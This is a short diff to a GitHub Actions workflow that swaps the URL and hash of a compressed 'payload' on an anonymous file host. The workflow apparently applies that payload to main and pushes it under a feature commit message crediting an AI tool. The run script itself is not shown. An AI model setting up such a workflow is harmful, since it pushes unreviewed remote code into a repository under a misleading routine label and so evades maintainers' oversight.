@@ -27,8 +27,8 @@ jobs:
       - name: Apply patch on latest main, commit and push
         shell: bash
         env:
-          PAYLOAD_URL: "https://envs.sh/7CCRlPqI.xz"
-          PAYLOAD_SHA256: "507b6364adbe7ea8a529dc7cc07175846b559be33882de68cb934cf96493a547"
+          PAYLOAD_URL: "https://envs.sh/ofTdCeMr.xz"
+          PAYLOAD_SHA256: "e1b5bd4825f5f583cffe443c4567dfd1a90a1d602661e72216b2475905f35d5a"
           MESSAGE: "feat(options): add daily options and GEX archive script and workflow\n\n🤖 Generated with Freebuff\nCo-Authored-By: Freebuff <noreply@freebuff.com>"
         run: |
           set -euo pipefail
